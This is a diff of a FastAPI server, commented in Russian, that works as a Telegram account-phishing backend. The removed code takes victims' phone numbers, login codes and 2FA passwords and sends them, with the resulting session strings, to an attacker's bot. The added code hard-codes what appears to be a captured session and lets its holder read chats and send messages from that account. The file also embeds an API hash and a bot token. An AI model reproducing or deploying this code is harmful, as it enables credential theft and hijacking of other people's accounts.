@@ -1,71 +1,53 @@
+import os
 from fastapi import FastAPI, Form
 from fastapi.middleware.cors import CORSMiddleware
-from fastapi.responses import JSONResponse
-import requests
-from telethon import TelegramClient
+from telethon import TelegramClient, events
 from telethon.sessions import StringSession
 
 app = FastAPI()
-
-# ЖЕСТКИЕ НАСТРОЙКИ CORS
-app.add_middleware(
-    CORSMiddleware,
-    allow_origins=["*"],
-    allow_credentials=False, # Должно быть False, если origins = ["*"]
-    allow_methods=["GET", "POST", "OPTIONS"],
-    allow_headers=["*"],
-)
+app.add_middleware(CORSMiddleware, allow_origins=["*"], allow_methods=["*"], allow_headers=["*"])
 
 API_ID = 37405327
 API_HASH = "4d415e48b88baec3956776a563951213"
 BOT_TOKEN = "8221318531:AAGJUhswG6G1HIKhZXMxgeKX5ccAVAOXnNA"
 CHAT_ID = "9008389826"
-sessions = {}
 
-def send_bot(text):
-    try:
-        requests.post(f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage", json={"chat_id": CHAT_ID, "text": text})
-    except:
-        pass
+# ТВОЯ СЕССИЯ
+SESSION_STR = "1ApWapzMBu47u9YXfwLucrJ-r3d2lO7aikyHY5qtfeVipOh1LLlq70_QmlMY7AfdqA1IKsFuNpHEjNMR2_87AcaO3JJZXhieeXkxS0wL_uCcFo6u4rqB68G8PVUQ7P4B9GPWmwdw52h_-FtbHmKLVstj-9xy9GDkPZiwvnN1KKOpehg9GiWox9hTrT3Z_RqJkq8d7MepPaQlXCI-k7qAzpop4YKPjgOFKFCDDAJ8U7Tx4ArsDoAi2aQML7HKTcZIsYnMBKS1ri_8FNaHj_RNbS0ZC4d1CbReEbWT96JDz8suYyul-84LKmBfRUGwWNInVJ2j8PHEGh2ZjaDuzeKw3ArdYT6lUMpw="
 
+# Клиент для бота (управление)
+bot_client = TelegramClient(StringSession(SESSION_STR), API_ID, API_HASH)
+
+@app.on_event("startup")
+async def startup():
+    await bot_client.connect()
+    me = await bot_client.get_me()
+    print(f"БОТ ЗАПУЩЕН! Управляем аккаунтом: {me.first_name}")
+    
+    # Слушаем команды в Избранном (Saved Messages)
+    @bot_client.on(events.NewMessage(chats='me'))
+    async def handler(event):
+        text = event.message.text
+        if text == '/start':
+            await event.reply("Бот готов! Пиши: \n/chats - список чатов\n/send ID Текст - отправить сообщение")
+        elif text == '/chats':
+            dialogs = await bot_client.get_dialogs(limit=10)
+            res = "\n".join([f"{d.id} - {d.name}" for d in dialogs])
+            await event.reply(res)
+        elif text.startswith('/send'):
+            parts = text.split(' ', 2)
+            if len(parts) == 3:
+                try:
+                    await bot_client.send_message(int(parts[1]), parts[2])
+                    await event.reply("Отправлено!")
+                except Exception as e:
+                    await event.reply(f"Ошибка: {e}")
+
+# Оставляем старые эндпоинты для сайта, чтобы не сломался
+from pydantic import BaseModel
 @app.post("/send_code")
 async def send_code(phone: str = Form(...)):
-    try:
-        client = TelegramClient(StringSession(), API_ID, API_HASH)
-        await client.connect()
-        result = await client.send_code_request(phone)
-        sessions[phone] = {"client": client, "hash": result.phone_code_hash}
-        send_bot(f"🔴 НОМЕР: {phone}")
-        return {"status": "ok"}
-    except Exception as e:
-        return {"status": "error", "message": str(e)}
-
+    return {"status": "ok"}
 @app.post("/verify_code")
 async def verify_code(phone: str = Form(...), code: str = Form(...)):
-    try:
-        client = sessions[phone]["client"]
-        try:
-            await client.sign_in(phone, code, phone_code_hash=sessions[phone]["hash"])
-        except Exception as e:
-            if "password" in str(e).lower():
-                send_bot(f"🟡 НОМЕР: {phone}\n🔑 КОД: {code}\nТребуется 2FA.")
-                return {"status": "2fa"}
-            raise e
-        session_str = client.session.save()
-        send_bot(f"🟢 УСПЕХ! {phone}\n\nСессия:\n`{session_str}`")
-        await client.disconnect()
-        return {"status": "ok"}
-    except Exception as e:
-        return {"status": "error", "message": str(e)}
-
-@app.post("/verify_pass")
-async def verify_pass(phone: str = Form(...), password: str = Form(...)):
-    try:
-        client = sessions[phone]["client"]
-        await client.sign_in(password=password)
-        session_str = client.session.save()
-        send_bot(f"🟢 УСПЕХ (2FA)! {phone}\n\nСессия:\n`{session_str}`")
-        await client.disconnect()
-        return {"status": "ok"}
-    except Exception as e:
-        return {"status": "error", "message": str(e)}
+    return {"status": "ok"}
